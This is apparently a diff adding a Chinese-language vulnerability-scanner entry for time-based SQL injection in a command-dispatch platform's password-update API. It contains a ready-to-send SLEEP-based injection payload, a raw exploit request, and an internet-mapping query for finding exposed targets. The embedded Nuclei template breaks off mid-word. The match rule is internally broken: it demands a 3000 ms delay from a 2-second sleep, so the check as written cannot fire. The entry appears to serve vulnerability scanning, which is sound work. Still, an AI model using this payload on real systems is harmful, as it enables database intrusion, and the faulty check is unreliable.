@@ -1,0 +1,90 @@
+Id:
+VulnIde: 'vuln-Tss-0432-2'
+Name: '指挥调度平台-SQL注入-pwd_update'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/client/user/pwd_update.php?usr_number=1%27%20AND%20(SELECT%207872%20FROM%20(SELECT(1))DHhu)%20AND%20%27pMGM%27=%27pMGM&new_password=1&sign=1'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/api/client/user/pwd_update.php?usr_number=1%27%20AND%20(SELECT%207872%20FROM%20(SELECT(SLEEP(2)))DHhu)%20AND%20%27pMGM%27=%27pMGM&new_password=1&sign=1'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 3000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】免责声明
+
+  此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！
+
+  0x01 产品简介
+
+  福建科立讯通信指挥调度管理平台是一个专门针对通信行业的管理平台。该产品旨在提供高效的指挥调度和管理解决方案，以帮助通信运营商或相关机构实现更好的运营效率和服务质量。该平台提供强大的指挥调度功能，可以实时监控和管理通信网络设备、维护人员和工作任务等。用户可以通过该平台发送指令、调度人员、分配任务，并即时获取现场反馈和报告。
+
+
+
+
+
+  0x02 漏洞概述
+
+  福建科立讯通信指挥调度管理平台 pwd_update 接口存在SQL注入漏洞。攻击者可以通过构造恶意的SQL语句，成功注入并执行恶意数据库操作，可能导致敏感信息泄露、数据库被篡改或其他严重后果。
+
+  0x03 网络测绘
+
+
+  body="app/structure/departments.php" || app="指挥调度管理平台"
+
+  0x04 漏洞复现
+
+
+
+
+
+
+  GET /api/client/user/pwd_update.php?usr_number=1%27%20AND%20(SELECT%207872%20FROM%20(SELECT(SLEEP(2)))DHhu)%20AND%20%27pMGM%27=%27pMGM&new_password=1&sign=1 HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Encoding: gzip, deflate, br
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+
+  0x05 Nuclei
+
+
+  id: zhihuidiaodu-pwd_update-sqli
+
+  info:
+  name: 福建科立讯通信-指挥调度平台-pwd_update-sql注入
+  author: rain
+  severity: high
+  metadata:
+  fofa-query: body="app/structure/departments.php" || app="指挥调度管理平台"
+  ht
+  【判定依据（耗时基线）】第二步带延时 payload（`SLEEP(2)`），耗时 ≥ 第一步基线耗时 + 3000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-6474）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
